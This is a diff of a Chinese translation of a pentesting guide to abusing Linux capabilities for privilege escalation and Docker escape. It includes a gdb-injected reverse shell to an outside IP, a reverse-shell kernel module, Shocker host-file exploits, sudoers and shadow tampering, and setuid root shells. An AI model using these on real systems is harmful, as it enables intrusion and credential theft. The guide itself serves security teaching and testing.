+如果已安装 **GDB**（或者可以通过 `apk add gdb` 或 `apt install gdb` 等方式安装），你可以**调试一个可见的主机进程**，并让它调用 `system` 函数。这要求在目标的用户命名空间中有效具备 `CAP_SYS_PTRACE`，并且能看到主机 PID；**不**需要 `CAP_SYS_ADMIN`。不过，Yama、不可转储状态、seccomp 和 LSM 策略仍可能阻止附加。
 
 ```bash
 gdb -p 1234
@@ -632,14 +632,14 @@ gdb -p 1234
 (gdb) call (void)system("bash -c 'bash -i >& /dev/tcp/192.168.115.135/5656 0>&1'")
 ```
 
-你无法看到所执行命令的输出，但该命令会由那个进程执行（所以要获取一个 rev shell）。
+你将无法看到已执行命令的输出，但该进程会执行这条命令（因此可以获得反向 Shell）。
 
 > [!WARNING]
-> 如果遇到错误 "No symbol "system" in current context."，请查看前面的示例，了解如何通过 gdb 在程序中加载 shellcode。
+> 如果出现错误“当前上下文中没有符号 ‘system’。”，请查看前面的示例，了解如何通过 gdb 在程序中加载 shellcode。
 
-**使用环境变量的示例（Docker breakout）- Shellcode Injection**
+**环境示例（Docker 逃逸）- Shellcode 注入**
 
-你可以使用以下命令检查 Docker 容器中启用的 capabilities：
+你可以使用以下命令检查 Docker 容器中启用的功能：
 
 ```bash
 capsh --print
@@ -654,29 +654,29 @@ gid=0(root)
 groups=0(root
 ```
 
-列出在 **host** 中运行的 **processes**：`ps -eaf`
+列出 **主机**上正在运行的**进程**：`ps -eaf`
 
-1. 获取 **architecture**：`uname -m`
-2. 查找适用于该 architecture 的 **shellcode**（[https://www.exploit-db.com/exploits/41128](https://www.exploit-db.com/exploits/41128)）
-3. 查找可将 **shellcode** **inject** 到进程内存中的 **program**（[https://github.com/0x00pf/0x00sec_code/blob/master/mem_inject/infect.c](https://github.com/0x00pf/0x00sec_code/blob/master/mem_inject/infect.c)）
-4. 在 program 中 **修改** **shellcode** 并 **编译**：`gcc inject.c -o inject`
-5. **Inject** 并获取你的 **shell**：`./inject 299; nc 172.17.0.1 5600`
+1. 获取**架构**：`uname -m`
+2. 查找适用于该架构的 **shellcode**（[https://www.exploit-db.com/exploits/41128](https://www.exploit-db.com/exploits/41128)）
+3. 找到一个**程序**，将 **shellcode** **注入**进程内存（[https://github.com/0x00pf/0x00sec_code/blob/master/mem_inject/infect.c](https://github.com/0x00pf/0x00sec_code/blob/master/mem_inject/infect.c)）
+4. 在程序中**修改** **shellcode**，然后**编译**：`gcc inject.c -o inject`
+5. **注入**并获取你的 **Shell**：`./inject 299; nc 172.17.0.1 5600`
 
 ## CAP_SYS_MODULE
 
-**[`CAP_SYS_MODULE`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** 允许进程 **加载和卸载内核模块（`init_module(2)`、`finit_module(2)` 和 `delete_module(2)` 系统调用）**，从而直接访问内核的核心操作。此 capability 会带来严重的安全风险，因为加载模块可以修改内核行为，并可能破坏隔离边界。<sup>[[6]](#references)[[14]](#references)</sup>
-在普通的 rootful Linux 容器中，此操作针对的是 **共享的 host kernel**，因此可以直接突破容器隔离。该 capability 必须在初始 user namespace 中生效，因为模块加载不受 namespace 隔离。使用 gVisor、Kata 或 Hyper-V 等 userspace-kernel 或 VM 隔离运行时，会改变可访问的 kernel 边界。不过，`modules_disabled`、kernel lockdown、签名强制、seccomp 或 LSM 仍可阻止模块加载。<sup>[[14]](#references)</sup>
+**[`CAP_SYS_MODULE`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** 赋予进程**加载和卸载内核模块（系统调用 `init_module(2)`、`finit_module(2)` 和 `delete_module(2)`）** 的权限，使其能够直接访问内核的核心操作。此功能会带来严重的安全风险，因为加载模块可能会改变内核行为，并可能突破隔离边界。<sup>[[6]](#references)[[14]](#references)</sup>
+在普通的、以 root 权限运行的 Linux 容器中， 它的目标是**共享的主机内核**，因此可直接导致逃逸。此功能必须在初始用户命名空间中生效，因为模块加载不受命名空间隔离。gVisor、Kata 或 Hyper-V 等用户空间内核或虚拟机隔离运行时，会改变可触及的内核边界。模块加载仍可能被 `modules_disabled`、内核锁定、签名强制验证、seccomp 或 LSM 阻止。<sup>[[14]](#references)</sup>
 
 **二进制文件示例**
 
-在以下示例中，二进制文件 **`python`** 具有此 capability。
+在以下示例中，二进制文件 **`python`** 具有此功能。
 
 ```bash
 getcap -r / 2>/dev/null
 /usr/bin/python2.7 = cap_sys_module+ep
 ```
 
-默认情况下，**`modprobe`** 命令会在 **`/lib/modules/$(uname -r)`** 目录中检查依赖项列表和映射文件。\
+默认情况下，**`modprobe`** 命令会在目录 **`/lib/modules/$(uname -r)`** 中查找依赖项列表和映射文件。\
 要利用这一点，我们来创建一个伪造的 **lib/modules** 文件夹：
 
 ```bash
@@ -684,13 +684,13 @@ mkdir lib/modules -p
 cp -a /lib/modules/5.0.0-20-generic/ lib/modules/$(uname -r)
 ```
 
-然后**编译下面 2 个示例中的内核模块，并将其复制到此文件夹：**
+然后**编译内核模块（下面有两个示例），并将其复制**到此文件夹：
 
 ```bash
 cp reverse-shell.ko lib/modules/$(uname -r)/
 ```
 
-最后，执行所需的 Python 代码以加载此内核模块：
+最后，执行所需的 Python 代码来加载这个内核模块：
 
 ```python
 import kmod
@@ -701,18 +701,18 @@ km.modprobe("reverse-shell")
 
 **二进制文件示例 2**
 
-在以下示例中，二进制文件 **`kmod`** 具有此能力。
+在以下示例中，二进制文件 **`kmod`** 具有此功能。
 
 ```bash
 getcap -r / 2>/dev/null
 /bin/kmod = cap_sys_module+ep
 ```
 
-这意味着可以使用 **`insmod`** 命令插入内核模块。按照下面的示例，滥用此权限获取 **reverse shell**。
+这意味着可以使用 **`insmod`** 命令插入内核模块。请按照以下示例，滥用此权限获取**反向 Shell**。
 
-**使用环境的示例（Docker breakout）**
+**环境示例（Docker 容器逃逸）**
 
-你可以使用以下命令检查 Docker 容器中已启用的 capabilities：
+你可以使用以下命令检查 Docker 容器中启用的能力：
 
 ```bash
 capsh --print
@@ -727,9 +727,9 @@ gid=0(root)
 groups=0(root)
 ```
 
-在前面的输出中，可以看到 **SYS_MODULE** capability 已启用。<sup>[[14]](#references)</sup>
+在上面的输出中，可以看到已启用 **SYS_MODULE** 能力。<sup>[[14]](#references)</sup>
 
-**创建**将执行 reverse shell 的 **kernel module**，以及用于**编译**它的 **Makefile**：
+**创建**用于执行反向 Shell 的**内核模块**，以及用于**编译**它的 **Makefile**：
 
 ```c:reverse-shell.c
 #include <linux/kmod.h>
@@ -766,7 +766,7 @@ clean:
 ```
 
 > [!WARNING]
-> Makefile 中每个 make 单词前的空白字符**必须是制表符，不能是空格**！
+> Makefile 中每个 make 单词前的空白字符!**必须是制表符，不能是空格**
 
 执行 `make` 进行编译。
 
@@ -777,7 +777,7 @@ sudo apt update
 sudo apt full-upgrade
 ```
 
-最后，在一个 shell 中启动 `nc`，再从另一个 shell 中**加载模块**，你就会在 nc 进程中捕获到 shell：
+最后，在一个 Shell 中启动 `nc`，然后在另一个 Shell 中**加载模块**，即可在 nc 进程中捕获 Shell：
 
 ```bash
 #Shell 1
@@ -787,20 +787,20 @@ nc -lvnp 4444
 insmod reverse-shell.ko #Launch the reverse shell
 ```
 
-**此技术的代码复制自“Abusing SYS_MODULE Capability”实验室，来源：**[**https://www.pentesteracademy.com/**](https://www.pentesteracademy.com).<sup>[[1]](#references)</sup>
+**此技术的代码复制自“滥用 SYS_MODULE 能力”实验室，见** [**https://www.pentesteracademy.com/**](https://www.pentesteracademy.com)。<sup>[[1]](#references)</sup>
 
-此技术的另一个示例见 [https://www.cyberark.com/resources/threat-research-blog/how-i-hacked-play-with-docker-and-remotely-ran-code-on-the-host](https://www.cyberark.com/resources/threat-research-blog/how-i-hacked-play-with-docker-and-remotely-ran-code-on-the-host)
+有关此技术的另一个示例，请参见 [https://www.cyberark.com/resources/threat-research-blog/how-i-hacked-play-with-docker-and-remotely-ran-code-on-the-host](https://www.cyberark.com/resources/threat-research-blog/how-i-hacked-play-with-docker-and-remotely-ran-code-on-the-host)
 
 ## CAP_DAC_READ_SEARCH
 
-[**CAP_DAC_READ_SEARCH**](https://man7.org/linux/man-pages/man7/capabilities.7.html) 允许进程**绕过文件读取权限检查，以及目录读取和执行权限检查**。它还授权使用 `open_by_handle_at(2)`，该调用会将有效的文件句柄相对于同一挂载文件系统的挂载文件描述符进行解析。它不会自动暴露进程挂载命名空间之外的所有文件。要通过文件句柄逃逸，还需要可关联到主机的文件系统引用、有效或可发现的句柄、兼容的文件系统和存储布局，并且不能被运行时或 LSM 阻止。历史上的 Docker “Shocker”技术在受影响的布局中展示了这种组合，[此处](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3)对此进行了分析。<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
-**这意味着你可以绕过文件读取权限检查，以及目录读取/执行权限检查**。<sup>[[14]](#references)</sup>
+[**CAP_DAC_READ_SEARCH**](https://man7.org/linux/man-pages/man7/capabilities.7.html) 允许进程**绕过文件读取权限以及目录读取和执行权限检查**。它还允许使用 `open_by_handle_at(2)`，该调用会根据同一已挂载文件系统的挂载文件描述符解析有效的文件句柄。它不会自动暴露进程挂载命名空间之外的所有文件。要通过文件句柄逃逸，还需要与主机相关的文件系统引用、有效或可发现的句柄、兼容的文件系统和存储布局，并且不能受到运行时或 LSM 的阻止。历史上的 Docker“Shocker”技术在受影响的布局中展示了这种组合， 相关分析见[此处](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3)。<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+**这意味着你可以绕过文件读取权限检查以及目录读取/执行权限检查**。<sup>[[14]](#references)</sup>
 
-对于携带此 capability 的**自定义可执行文件**，请检查它读取什么，以及向调用方返回什么。一个文件扫描辅助程序如果接受调用方指定的受保护路径和前缀长度，然后泄露该前缀的完整摘要，就可能充当文件读取 oracle：恢复前 `n-1` 个字节后，针对每个可能的下一个字节计算候选摘要，并与该辅助程序返回的长度为 `n` 的摘要进行比较。这并不依赖于找到密码学碰撞，也不特指 MD5；它依赖于重复的指定长度查询，以及可见且确定性的摘要。仅有整个文件的摘要，并不能证明存在相同的攻击路径。请确认调用方能够执行该辅助程序、文件 capability 会生效、指定路径在其挂载命名空间中可访问，并且输入/输出行为确实存在。在被动枚举期间，不要仅为了测试而运行未知的特权辅助程序。
+对于携带此能力的**自定义可执行文件**，请检查它读取什么内容，以及向调用方返回什么内容。某个文件扫描辅助程序若接受调用方指定的受保护路径和前缀长度，然后返回该前缀的完整摘要，就可能充当文件读取预言机：恢复前 `n-1` 个字节后， 将每个可能的下一个字节对应的候选摘要，与辅助程序针对长度为 `n` 的前缀返回的摘要进行比较。这不依赖于找到密码学碰撞，也不特定依赖 MD5；它依赖于反复进行指定长度的查询，并且摘要可见且确定。没有前缀控制的整文件摘要，无法证明存在相同的读取途径。请确认调用方能够执行该辅助程序、其文件能力能够生效、所选路径在其挂载命名空间中可访问，并且确实存在相应的输入/输出行为。不要仅为了在被动枚举期间测试这一点而运行未知的特权辅助程序。
 
 **二进制文件示例**
 
-该二进制文件可以读取其命名空间中可访问的文件。因此，如果 `tar` 这样的文件具有此 capability，它就可以读取 shadow 文件：
+该二进制文件可以读取其命名空间中可访问的文件。因此，如果像 `tar` 这样的文件具有此能力，就可以读取 shadow 文件：
 
 ```bash
 cd /etc
@@ -809,9 +809,9 @@ cd /tmp
 tar -cxf shadow.tar.gz
 ```
 
-**binary2 示例**
+**使用 binary2 的示例**
 
-在这种情况下，假设 **`python`** 二进制文件具有此 capability。要列出 root 文件，可以执行：
+在此示例中，假设 **`python`** 二进制文件具有此能力。要列出根目录中的文件，可以执行：
 
 ```python
 import os
@@ -820,15 +820,15 @@ for r, d, f in os.walk('/root'):
         print(filename)
 ```
 
-而要读取文件，你可以这样做：
+要读取文件，可以执行：
 
 ```python
 print(open("/etc/shadow", "r").read())
 ```
 
-**环境中的示例（Docker breakout）**
+**环境示例（Docker 逃逸）**
 
-你可以使用 `capsh --print` 检查 Docker 容器中已启用的 capabilities。<sup>[[14]](#references)[[26]](#references)</sup>
+你可以使用 `capsh --print` 检查 Docker 容器中启用的能力。<sup>[[14]](#references)[[26]](#references)</sup>
 
 ```
 capsh --print
@@ -843,11 +843,11 @@ gid=0(root)
 groups=0(root)
 ```
 
-在前面的输出中可以看到，**DAC_READ_SEARCH** capability 已启用。它可以绕过 DAC 读取/搜索检查，并允许使用 `open_by_handle_at(2)`；它本身并不是进程调试 capability。<sup>[[14]](#references)</sup>
+在上面的输出中，可以看到已启用 **DAC_READ_SEARCH** 能力。它会绕过 DAC 读取/搜索检查，并允许使用 `open_by_handle_at(2)`；但它本身并不是一种进程调试能力。<sup>[[14]](#references)</sup>
 
-你可以在 [https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3) 了解以下 exploit 的工作原理。简而言之，**CAP_DAC_READ_SEARCH** 允许在不进行权限检查的情况下遍历文件系统，并允许使用 `open_by_handle_at(2)`；当相关 namespaces 和 mounts 可访问时，这可能会暴露其他进程打开的文件。<sup>[[13]](#references)[[14]](#references)</sup>
+你可以在[https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3)了解以下漏洞利用的工作原理，简而言之， **CAP_DAC_READ_SEARCH** 允许在不进行权限检查的情况下遍历文件系统，并允许使用 `open_by_handle_at(2)`；当相关命名空间和挂载点可访问时，这可能会暴露由其他进程打开的文件。<sup>[[13]](#references)[[14]](#references)</sup>
 
-滥用这些权限来读取主机文件的原始 exploit 位于此处：[http://stealth.openwall.net/xSports/shocker.c](http://stealth.openwall.net/xSports/shocker.c)；以下是一个**修改版，你可以将要读取的文件作为第一个参数传入，并将结果转储到文件中**。<sup>[[12]](#references)</sup>
+可在此处找到利用这些权限读取主机文件的原始漏洞利用代码：[http://stealth.openwall.net/xSports/shocker.c](http://stealth.openwall.net/xSports/shocker.c)；以下是一个**修改版，允许将要读取的文件作为第一个参数传入，并将结果转储到文件中**。<sup>[[12]](#references)</sup>
 
 ```c
 #include <stdio.h>
@@ -1000,22 +1000,22 @@ int main(int argc,char* argv[] )
 ```
 
 > [!WARNING]
-> exploit 需要找到指向某个挂载在 host 上的对象的指针。原始 exploit 使用文件 /.dockerinit，而这个修改版使用 /etc/hostname。如果 exploit 无法运行，可能需要设置其他文件。要查找挂载在 host 上的文件，只需执行 mount 命令：
+> 该漏洞利用需要找到一个指向主机上某个挂载对象的指针。原始版本使用文件 /.dockerinit，而这个修改版使用 /etc/hostname。如果漏洞利用不起作用，可能需要设置其他文件。要查找主机上挂载的文件，只需执行 mount 命令：
 
-![CAP SYS MODULE - CAP DAC READ SEARCH：exploit 需要找到指向某个挂载在 host 上的对象的指针。原始 exploit 使用文件 /.dockerinit，而这个修改版使用……](<../../images/image (407) (1).png>)
+![CAP SYS MODULE - CAP DAC READ SEARCH：该漏洞利用需要找到一个指向主机上某个挂载对象的指针。原始版本使用文件 /.dockerinit，而这个修改版使用……](<../../images/image (407) (1).png>)
 
-**此技术的代码复制自** [**https://www.pentesteracademy.com/**](https://www.pentesteracademy.com) **的 “Abusing DAC_READ_SEARCH Capability” lab。**<sup>[[1]](#references)</sup>
+**此技术的代码复制自** [**https://www.pentesteracademy.com/**](https://www.pentesteracademy.com) 的“滥用 DAC_READ_SEARCH 能力”实验室。<sup>[[1]](#references)</sup>
 
 
 ## CAP_DAC_OVERRIDE
 
-**此 capability 会绕过文件读写权限检查以及大多数执行权限检查**；执行常规文件仍要求至少设置一个执行位。它不会覆盖只读挂载、不可变状态或 LSM 拒绝。<sup>[[14]](#references)</sup>
+**此能力会绕过文件读写权限检查以及大多数执行权限检查**；但要执行普通文件，仍至少需要设置一个执行位。它无法覆盖只读挂载、不可变状态或 LSM 拒绝。<sup>[[14]](#references)</sup>
 
-查找因加入特权组而变得可读或可写的文件；有用的目标取决于目标文件的所有者和 mode 位。<sup>[[14]](#references)</sup>
+查找因属于特权组而变得可读或可写的文件；有用的目标取决于目标文件的所有者和权限位。<sup>[[14]](#references)</sup>
 
-**使用 binary 的示例**
+**使用二进制文件的示例**
 
-在此示例中，vim 拥有此 capability，因此你可以修改任何文件，例如 _passwd_、_sudoers_ 或 _shadow_：
+在此示例中，vim 具有此能力，因此你可以修改 _passwd_、_sudoers_ 或 _shadow_ 等任意文件：
 
 ```bash
 getcap -r / 2>/dev/null
@@ -1024,9 +1024,9 @@ getcap -r / 2>/dev/null
 vim /etc/sudoers #To overwrite it
 ```
 
-**示例：二进制文件 2**
+**使用二进制文件的示例 2**
 
-在此示例中，**`python`** 二进制文件将具有此 capability。你可以使用 python 覆写任何文件：
+在此示例中，**`python`** 二进制文件具有此能力。你可以使用 Python 覆盖任意文件：
 
 ```python
 file=open("/etc/sudoers","a")
@@ -1034,12 +1034,12 @@ file.write("yourusername ALL=(ALL) NOPASSWD:ALL")
 file.close()
 ```
 
-**使用环境变量 + CAP_DAC_READ_SEARCH 的示例（Docker breakout）**
+**环境示例 + CAP_DAC_READ_SEARCH（Docker 逃逸）**
 
-`CAP_DAC_READ_SEARCH` 允许调用 `open_by_handle_at(2)`，但**不会**绕过写入权限检查。通过已解析的 handle 写入，还需要进程的有效文件系统 UID/GID 或 ACL 具有写入权限，或者具备 `CAP_DAC_OVERRIDE`。与主机相关的文件系统引用、支持的文件 handle、可写挂载以及 runtime/LSM 策略也必须允许此操作。检查有效 capabilities 和身份；单凭任一 capability 都不能证明目标主机路径可写。参见 [capabilities(7)](https://man7.org/linux/man-pages/man7/capabilities.7.html) 和 [open_by_handle_at(2)](https://man7.org/linux/man-pages/man2/open_by_handle_at.2.html)。<sup>[[14]](#references)[[26]](#references)</sup>
+`CAP_DAC_READ_SEARCH` 允许使用 `open_by_handle_at(2)`，但**不会**绕过写入权限检查。通过已解析的句柄写入，还要求进程的有效文件系统 UID/GID 或 ACL 具有写入权限，或者拥有 `CAP_DAC_OVERRIDE`。此外，主机相关的文件系统引用、受支持的文件句柄、可写挂载以及运行时/LSM 策略都必须允许此操作。检查有效能力和身份；单独拥有任何一种能力都不能证明存在可写的宿主机目标。参见 [capabilities(7)](https://man7.org/linux/man-pages/man7/capabilities.7.html) 和 [open_by_handle_at(2)](https://man7.org/linux/man-pages/man2/open_by_handle_at.2.html)。<sup>[[14]](#references)[[26]](#references)</sup>
 
-首先阅读上一节中[**滥用 DAC_READ_SEARCH capability 读取主机上的任意文件**](linux-capabilities.md#cap_dac_read_search)，并**编译** exploit。\
-以下历史示例尝试使用 `O_RDWR` 打开已解析的文件；只有在满足前述文件系统和写入权限条件时才能成功：
+首先阅读上一节中[**滥用 DAC_READ_SEARCH 能力读取宿主机上的任意文件**](linux-capabilities.md#cap_dac_read_search)的内容，并**编译**该漏洞利用程序。\
+以下历史示例尝试使用 `O_RDWR` 打开解析后的文件；只有在满足前述文件系统和写入权限条件时才会成功：
 
 ```c
 #include <stdio.h>
@@ -1180,23 +1180,23 @@ int main(int argc, char * argv[]) {
 }
 ```
 
-为了逃逸 docker 容器，你可以从主机**下载**`/etc/shadow` 和 `/etc/passwd` 文件，向其中**添加**一个**新用户**，然后使用 **`shocker_write`** 覆盖它们。接着通过 **ssh** **访问**。
+为了逃离 Docker 容器，你可以从宿主机**下载** `/etc/shadow` 和 `/etc/passwd` 文件，向其中**添加**一个**新用户**， 并使用 **`shocker_write`** 覆盖这些文件。然后通过 **ssh** **访问**。
 
-**此技术的代码复制自** [**https://www.pentesteracademy.com**](https://www.pentesteracademy.com) **上的“Abusing DAC_OVERRIDE Capability”实验室。**<sup>[[1]](#references)</sup>
+**此技术的代码复制自“滥用 DAC_OVERRIDE 能力”实验室，来源于** [**https://www.pentesteracademy.com**](https://www.pentesteracademy.com)。<sup>[[1]](#references)</sup>
 
 ## CAP_CHOWN
 
-**此 capability 允许进程更改文件的所有权**。<sup>[[14]](#references)</sup>
+**此能力允许进程更改文件的所有者**。<sup>[[14]](#references)</sup>
 
 **二进制文件示例**
 
-假设 **`python`** 二进制文件拥有此 capability；你可以更改某个文件（例如 **`shadow`**）的所有者，然后在其他权限允许的情况下，利用由此获得的访问权限修改该文件：
+假设 **`python`** 二进制文件具有此能力；你可以更改诸如 **`shadow`** 之类文件的所有者，然后在其他权限允许的情况下，利用由此获得的访问权限来修改该文件：
 
 ```bash
 python -c 'import os;os.chown("/etc/shadow",1000,1000)'
 ```
 
-或者具有此 capability 的 **`ruby`** 二进制文件：
+或者，若 **`ruby`** 二进制文件具有此能力：
 
 ```bash
 ruby -e 'require "fileutils"; FileUtils.chown(1000, 1000, "/etc/shadow")'
@@ -1204,11 +1204,11 @@ ruby -e 'require "fileutils"; FileUtils.chown(1000, 1000, "/etc/shadow")'
 
 ## CAP_FOWNER
 
-**此 capability 可绕过许多文件操作的所有权检查，包括更改权限**。<sup>[[14]](#references)</sup>
+**此能力可绕过许多文件操作中的所有权检查，包括更改权限**。<sup>[[14]](#references)</sup>
 
 **二进制文件示例**
 
-如果 python 具有此 capability，你就可以修改 shadow 文件的权限、**更改 root 密码**并提升权限：
+如果 python 具有此能力，你就可以更改 shadow 文件的权限、**更改 root 密码**并提升权限：
 
 ```bash
 python -c 'import os; os.chmod("/etc/shadow", 0o666)'
@@ -1216,11 +1216,11 @@ python -c 'import os; os.chmod("/etc/shadow", 0o666)'
 
 ### CAP_SETUID
 
-**此 capability 允许进程更改其有效用户 ID，但须遵守内核强制执行的凭据和 capability 规则**。<sup>[[14]](#references)</sup>
+**此能力允许进程更改其有效用户 ID，但须遵循内核实施的凭据和能力规则**。<sup>[[14]](#references)</sup>
 
 **二进制文件示例**
 
-如果 python 拥有此 **capability**，你就可以很轻松地滥用它来将权限提升至 root：
+如果 python 具有此**能力**，你可以轻易滥用它来将权限提升至 root：
 
 ```python
 import os
@@ -1239,17 +1239,17 @@ os.setuid(0)
 os.system("/bin/bash")
 ```
 
-对于具有 effective `CAP_SETUID` 的**自定义**可执行文件，应检查可达的代码路径，而不是假设仅凭该 capability 就能获得 shell。传递给 [`printf`](https://man7.org/linux/man-pages/man3/printf.3.html) 并作为*格式字符串*的、由调用者控制的文本，可能会暴露或修改进程内存；要成功完成提权，仍取决于是否存在易受攻击的调用、可控输入，以及 `setuid(0)` 后执行的操作。如果该操作按名称启动外部 helper，请核实启动时的 effective identity、实际的 `PATH`，以及较早被搜索的目录是否可由调用者写入和遍历。无效的 file capability、`no_new_privs`、固定且可信的 helper 路径，或不可达的分支，都会改变结果。离线检查二进制文件或可用的源代码；在常规枚举期间，不要调用可疑的特权 helper。
+对于具有有效 `CAP_SETUID` 的**自定义**可执行文件，应检查可达的代码路径，而不要想当然地认为仅凭此能力就能获得 shell。将调用者可控的文本作为 [`printf`](https://man7.org/linux/man-pages/man3/printf.3.html) 的*格式字符串*传入，可能会泄露或修改进程内存；要实现有效的权限转换，仍然需要存在易受攻击的调用、可控输入，以及在 `setuid(0)` 之后执行的操作。如果该操作会按名称启动外部辅助程序，请核实启动时的有效身份、实际的 `PATH`，以及调用者是否能写入并遍历搜索路径中靠前的目录。无效的文件能力、`no_new_privs`、固定的可信辅助程序路径，或不可达的分支，都会改变结果。离线检查二进制文件或可用的源代码；日常枚举期间不要调用可疑的特权辅助程序。
 
 ## CAP_SETGID
 
-**此 capability 允许进程更改其 effective group ID，但须遵守内核强制执行的凭据和 capability 规则**。<sup>[[14]](#references)</sup>
+**此能力允许进程更改其有效组 ID，但须遵循内核实施的凭据和能力规则**。<sup>[[14]](#references)</sup>
 
-有很多文件可以**覆盖以提权，**[**你可以从这里获取思路**](../processes-crontab-systemd-dbus/payloads-to-execute.md#overwriting-a-file-to-escalate-privileges)。
+有很多文件可以**覆盖以提升权限，** [**可以从这里获取思路**](../processes-crontab-systemd-dbus/payloads-to-execute.md#overwriting-a-file-to-escalate-privileges)。
 
 **二进制文件示例**
 
-在这种情况下，你应该查找组可读取的有趣文件，因为你可以模拟任意组：
+在这种情况下，你应该寻找组可读取的有趣文件，因为你可以冒充任何组：
 
 ```bash
 #Find every file writable by a group
@@ -1260,7 +1260,7 @@ find /etc -maxdepth 1 -perm /g=w -exec ls -lLd {} \; 2>/dev/null
 find /etc -maxdepth 1 -perm /g=r -exec ls -lLd {} \; 2>/dev/null
 ```
 
-一旦找到可利用（读取或写入）以提升权限的文件，就可以通过以下方式**获取一个冒充目标组的 shell**：
+找到一个可以滥用（通过读取或写入）来提升权限的文件后，你可以使用以下方式**冒充该有用组并获取 shell**：
 
 ```python
 import os
@@ -1268,19 +1268,19 @@ os.setgid(42)
 os.system("/bin/bash")
 ```
 
-在这种情况下，冒充了 shadow 组，因此你可以读取文件 `/etc/shadow`：
+在这个例子中，我们冒充了 shadow 组，因此可以读取文件 `/etc/shadow`：
 
 ```bash
 cat /etc/shadow
 ```
 
-### 组合利用链：CAP_SETGID + CAP_CHOWN
+### <span class="translation-source-anchor" id="combined-chain-cap_setgid--cap_chown"></span>组合利用链：CAP_SETGID + CAP_CHOWN
 
-当同一个 helper 同时具备这两个 capability 时，可以采用以下实用利用链：
+当同一个辅助程序同时具备这两种能力时，一个实用的利用链是：
 
 1. 将 EGID 切换为 `shadow`（或其他特权组）。
-2. 对 `/etc/shadow` 使用 `chown`，将其 UID 设为你的 UID，同时保留 `shadow` 组。
-3. 读取目标哈希并破解/转向利用。
+2. 对 `/etc/shadow` 使用 `chown`，将所有者 UID 设置为你的 UID，同时保留组 `shadow`。
+3. 读取目标哈希并破解/转向其他目标。
 
 ```python
 import os
@@ -1294,17 +1294,17 @@ os.chown("/etc/shadow", LAB_UID, SHADOW_GID)
 os.system("grep '^root:' /etc/shadow > /tmp/root.hash")
 ```
 
-这样就无需直接获得完整的 root 权限，通常也足以通过凭据复用进行横向移动。
+这样就不必直接获取完整的 root 权限，而且通常足以利用凭据重用转向其他目标。
 
-如果已安装 **docker**，你可以**冒充** **docker 组**并滥用它，通过 [**docker socket** 提权](#writable-docker-socket)。
+如果已安装 **docker**，你可以**冒充** **docker 组**，并滥用它与[**docker 套接字**通信以提升权限](#writable-docker-socket)。
 
 ## CAP_SETFCAP
 
-**此 capability 允许进程设置文件 capabilities**。<sup>[[14]](#references)</sup>
+**此能力允许进程设置文件能力**。<sup>[[14]](#references)</sup>
 
 **二进制文件示例**
 
-如果 python 拥有此 **capability**，你可以非常轻松地滥用它，将权限提升至 root：
+如果 Python 具有此**能力**，你就可以轻松滥用它，将权限提升至 root：
 
 ```python:setcapability.py
 import ctypes, sys
@@ -1334,14 +1334,14 @@ python setcapability.py /usr/bin/python2.7
 ```
 
 > [!WARNING]
-> 新写入的文件 capability 集合会替换之前的集合；如果随后仅使用新 capability 执行该 helper，它可能不再保留 `CAP_SETFCAP`，从而无法更新其他文件。<sup>[[14]](#references)[[25]](#references)</sup>
+> 新写入的文件能力集会替换之前的能力集；如果随后执行辅助程序时仅带有新能力，它可能不再保留 `CAP_SETFCAP`，因而无法更新其他文件。<sup>[[14]](#references)[[25]](#references)</sup>
 
-获得 [SETUID 能力](linux-capabilities.md#cap_setuid)后，可以前往对应章节查看如何提升权限。
+获得 [SETUID 能力](linux-capabilities.md#cap_setuid)后，可以查看对应章节了解如何提升权限。
 
-**环境示例（Docker breakout）**
+**环境示例（Docker 容器逃逸）**
 
-Docker 文档中列出的默认 capability 集合包含 **CAP_SETFCAP**，但实际集合取决于 runtime 配置。<sup>[[19]](#references)</sup>
-你可以通过以下命令检查进程的 capabilities：
+Docker 文档中记载的默认能力集包含 **CAP_SETFCAP**，但实际能力集取决于运行时配置。<sup>[[19]](#references)</sup>
+你可以使用以下命令检查进程能力：
 
 ```bash
 cat /proc/`pidof bash`/status | grep Cap
@@ -1355,7 +1355,7 @@ capsh --decode=00000000a80425fb
 0x00000000a80425fb=cap_chown,cap_dac_override,cap_fowner,cap_fsetid,cap_kill,cap_setgid,cap_setuid,cap_setpcap,cap_net_bind_service,cap_net_raw,cap_sys_chroot,cap_mknod,cap_audit_write,cap_setfcap
 ```
 
-此 capability 允许写入文件 capabilities，但它本身不会将这些 capabilities 授予当前进程，也不会绕过执行该文件时应用的文件、bounding set 和 namespace 规则。<sup>[[14]](#references)</sup>
+此能力允许写入文件能力，但它本身不会向当前进程授予这些能力，也不会绕过执行文件时适用的文件、能力边界集和命名空间规则。<sup>[[14]](#references)</sup>
 
 ```bash
 getcap /usr/bin/gdb
@@ -1367,15 +1367,15 @@ setcap cap_sys_admin,cap_sys_ptrace+eip /usr/bin/gdb
 bash: /usr/bin/gdb: Operation not permitted
 ```
 
-文件允许的 capabilities 受进程的 capability bounding set 限制，而文件的 effective 位控制是否将文件的 permitted set 提升到进程的 effective set。这就是为什么向文件添加 capabilities 并不会自动让所有请求的 capability 在执行时都可用。<sup>[[14]](#references)</sup>
+文件的许可能力受进程能力边界集限制；文件的 effective 位则决定是否将文件的许可能力集提升到进程的有效能力集中。因此，向文件添加能力并不会自动使所有请求的能力在执行时都可用。<sup>[[14]](#references)</sup>
 
 ## CAP_SYS_RAWIO
 
-[**CAP_SYS_RAWIO**](https://man7.org/linux/man-pages/man7/capabilities.7.html) 提供多种敏感操作，包括访问 `/dev/mem`、`/dev/kmem` 或 `/proc/kcore`，修改 `mmap_min_addr`，调用 `ioperm(2)` 和 `iopl(2)` 系统调用，以及执行各种磁盘命令。此 capability 还会启用 `FIBMAP ioctl(2)`，这在[过去](http://lkml.iu.edu/hypermail/linux/kernel/9907.0/0132.html)曾引发问题。根据 man page，持有者还可以对其他设备执行一系列特定于设备的操作。<sup>[[14]](#references)</sup>
